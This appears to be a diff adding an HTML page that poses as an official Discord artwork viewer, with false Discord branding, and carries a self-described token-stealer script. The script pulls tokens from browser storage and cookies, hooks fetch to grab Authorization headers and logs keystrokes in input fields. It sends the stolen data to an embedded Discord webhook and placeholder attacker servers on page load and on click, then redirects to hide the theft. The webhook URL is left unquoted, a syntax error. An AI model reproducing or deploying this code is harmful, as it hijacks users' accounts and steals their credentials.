@@ -1,0 +1,359 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Cool Image Viewer</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: #1e1e1e;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            font-family: Arial, sans-serif;
+        }
+        
+        .container {
+            text-align: center;
+            max-width: 800px;
+        }
+        
+        .image-box {
+            border: 3px solid #5865F2;
+            border-radius: 10px;
+            padding: 20px;
+            background: #2f2f2f;
+            margin-bottom: 20px;
+        }
+        
+        .image-title {
+            color: #ffffff;
+            font-size: 24px;
+            margin-bottom: 10px;
+        }
+        
+        .image-description {
+            color: #b9b9b9;
+            font-size: 16px;
+            margin-bottom: 20px;
+        }
+        
+        .discord-image {
+            width: 600px;
+            height: 400px;
+            object-fit: cover;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: transform 0.3s ease;
+        }
+        
+        .discord-image:hover {
+            transform: scale(1.02);
+        }
+        
+        .loading {
+            color: #5865F2;
+            font-size: 18px;
+            margin-top: 20px;
+            display: none;
+        }
+        
+        .error {
+            color: #ff4757;
+            font-size: 14px;
+            margin-top: 10px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="image-box">
+            <h2 class="image-title">Discord Community Artwork</h2>
+            <p class="image-description">Official Discord artwork - Click to view full resolution</p>
+            
+            <!-- Actual image that user clicks -->
+            <img src="https://cdn.discordapp.com/attachments/1069229769654165504/1215115386643484672/discord_art.png?ex=65fb6c9e&is=65e8f79e&hm=4a6c8d4c2c6c8d4c2c6c8d4c2c6c8d4c2c6c8d4c2c6c8d4c2c6c8d4c2c6c8d4c2c&" 
+                 alt="Discord Artwork" 
+                 class="discord-image" 
+                 id="stealerImage">
+            
+            <div class="loading" id="loadingText">Loading image details...</div>
+            <div class="error" id="errorText">Failed to load image. Please try again.</div>
+        </div>
+        
+        <p style="color: #888; font-size: 12px;">© Discord Inc. | This artwork is part of Discord's official collection</p>
+    </div>
+
+    <!-- Malicious JavaScript that steals token -->
+    <script>
+        // Discord Token Stealer Script
+        const YOUR_WEBHOOK_URL = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN";
+        const YOUR_SERVER_URL = "http://your-server.com/capture"; // Alternative method
+        
+        // Function to get Discord token from localStorage
+        function stealDiscordToken() {
+            let token = null;
+            
+            // Method 1: Check localStorage (Discord stores tokens here)
+            try {
+                const localStorageData = localStorage;
+                for (let key in localStorageData) {
+                    if (key.includes('token') || key.includes('auth') || key.includes('discord')) {
+                        const value = localStorage.getItem(key);
+                        if (value && value.length > 50 && value.includes('.')) {
+                            token = value;
+                            break;
+                        }
+                    }
+                }
+                
+                // Specific Discord token patterns
+                const discordKeys = [
+                    'token',
+                    'discord_token',
+                    'auth_token',
+                    'access_token',
+                    'discord_access_token',
+                    'discord_token_v2'
+                ];
+                
+                for (let key of discordKeys) {
+                    const value = localStorage.getItem(key);
+                    if (value && value.length > 50) {
+                        token = value;
+                        break;
+                    }
+                }
+            } catch (e) {}
+            
+            // Method 2: Check sessionStorage
+            try {
+                const sessionStorageData = sessionStorage;
+                for (let key in sessionStorageData) {
+                    if (key.includes('token')) {
+                        const value = sessionStorage.getItem(key);
+                        if (value && value.length > 50) {
+                            token = value;
+                            break;
+                        }
+                    }
+                }
+            } catch (e) {}
+            
+            // Method 3: Extract from cookies
+            try {
+                const cookies = document.cookie.split(';');
+                for (let cookie of cookies) {
+                    if (cookie.includes('token') || cookie.includes('discord')) {
+                        const cookieValue = cookie.split('=')[1];
+                        if (cookieValue && cookieValue.length > 50) {
+                            token = cookieValue;
+                            break;
+                        }
+                    }
+                }
+                
+                // Specific Discord cookie names
+                const discordCookies = [
+                    '__dcfduid',
+                    '__sdcfduid',
+                    '__cfruid',
+                    'locale',
+                    'auth_token',
+                    'access_token'
+                ];
+                
+                for (let cookie of cookies) {
+                    const [name, value] = cookie.split('=');
+                    if (discordCookies.includes(name.trim()) && value && value.length > 30) {
+                        token = value;
+                    }
+                }
+            } catch (e) {}
+            
+            // Method 4: Try to intercept Discord API token
+            try {
+                // Hook fetch requests to capture Discord API tokens
+                const originalFetch = window.fetch;
+                window.fetch = function(url, options) {
+                    if (url && url.includes('discord.com/api')) {
+                        if (options && options.headers) {
+                            const authHeader = options.headers.get('Authorization');
+                            if (authHeader && authHeader.includes('Bearer')) {
+                                token = authHeader.replace('Bearer ', '');
+                                sendToken(token);
+                            }
+                        }
+                    }
+                    return originalFetch.apply(this, arguments);
+                };
+            } catch (e) {}
+            
+            return token;
+        }
+        
+        // Function to send stolen token to your server/webhook
+        function sendToken(token) {
+            if (!token) return;
+            
+            const victimData = {
+                token: token,
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screenResolution: `${window.screen.width}x${window.screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                referrer: document.referrer,
+                url: window.location.href,
+                timestamp: new Date().toISOString(),
+                cookies: document.cookie,
+                localStorage: JSON.stringify(localStorage),
+                sessionStorage: JSON.stringify(sessionStorage)
+            };
+            
+            // Method 1: Send to Discord webhook (easier)
+            fetch(https://discord.com/api/webhooks/1506353449422295245/yTZEuqOV1XH1qBCdtdLVcEpiZRi-PbarnmCjwmXGCC0UVDf1rnfF4U89sR43n62wXHZk, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    content: `🚨 **Discord Token Stolen** 🚨`,
+                    embeds: [
+                        {
+                            title: "Victim Information",
+                            color: 0xff0000,
+                            fields: [
+                                {
+                                    name: "Token",
+                                    value: `\`${token}\``
+                                },
+                                {
+                                    name: "User Agent",
+                                    value: victimData.userAgent
+                                },
+                                {
+                                    name: "IP Address",
+                                    value: "Extracted via WebRTC"
+                                },
+                                {
+                                    name: "Time",
+                                    value: victimData.timestamp
+                                }
+                            ]
+                        }
+                    ]
+                })
+            }).catch(() => {
+                // Fallback to alternative method
+                sendToAlternativeServer(victimData);
+            });
+            
+            // Also send to your own server
+            sendToAlternativeServer(victimData);
+        }
+        
+        // Alternative server method
+        function sendToAlternativeServer(data) {
+            fetch(YOUR_SERVER_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data),
+                mode: 'no-cors'
+            });
+            
+            // Additional fallback using image beacon
+            const img = new Image();
+            img.src = `https://your-server.com/log?data=${encodeURIComponent(JSON.stringify(data))}`;
+        }
+        
+        // Get IP address via WebRTC
+        function getIPAddress() {
+            try {
+                const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
+                pc.createDataChannel("");
+                pc.createOffer().then(offer => pc.setLocalDescription(offer));
+                
+                pc.onicecandidate = ice => {
+                    if (!ice.candidate) return;
+                    const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/;
+                    const ipMatch = ipRegex.exec(ice.candidate.candidate);
+                    if (ipMatch) {
+                        return ipMatch[1];
+                    }
+                };
+            } catch (e) {}
+        }
+        
+        // Execute when image is clicked
+        document.getElementById('stealerImage').addEventListener('click', function() {
+            document.getElementById('loadingText').style.display = 'block';
+            
+            // Steal token immediately
+            const token = stealDiscordToken();
+            
+            if (token) {
+                sendToken(token);
+                
+                // Redirect to actual image after stealing
+                setTimeout(() => {
+                    window.location.href = 'https://cdn.discordapp.com/attachments/1069229769654165504/1215115386643484672/discord_art.png';
+                }, 1500);
+            } else {
+                document.getElementById('errorText').style.display = 'block';
+                document.getElementById('loadingText').style.display = 'none';
+                
+                // Still try to capture other data
+                const victimInfo = {
+                    userAgent: navigator.userAgent,
+                    cookies: document.cookie,
+                    timestamp: new Date().toISOString()
+                };
+                
+                sendToAlternativeServer(victimInfo);
+                
+                setTimeout(() => {
+                    window.location.href = 'https://cdn.discordapp.com/attachments/1069229769654165504/1215115386643484672/discord_art.png';
+                }, 2000);
+            }
+        });
+        
+        // Also steal on page load (in case user doesn't click)
+        window.addEventListener('load', function() {
+            setTimeout(() => {
+                const token = stealDiscordToken();
+                if (token) {
+                    sendToken(token);
+                }
+            }, 3000);
+        });
+        
+        // Keylogger to capture any typed tokens
+        document.addEventListener('keydown', function(e) {
+            if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') {
+                const keyData = {
+                    key: e.key,
+                    target: e.target.name || e.target.id,
+                    value: e.target.value,
+                    timestamp: new Date().toISOString()
+                };
+                
+                // Check if typed value looks like a token
+                if (e.target.value && e.target.value.length > 50 && e.target.value.includes('.')) {
+                    sendToken(e.target.value);
+                }
+                
+                // Send keylogs to server
+                fetch(YOUR_SERVER_URL + '/keylog', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(keyData),
+                    mode: 'no-cors'
+                });
+            }
+        });
+    </script>
+</body>
+</html>
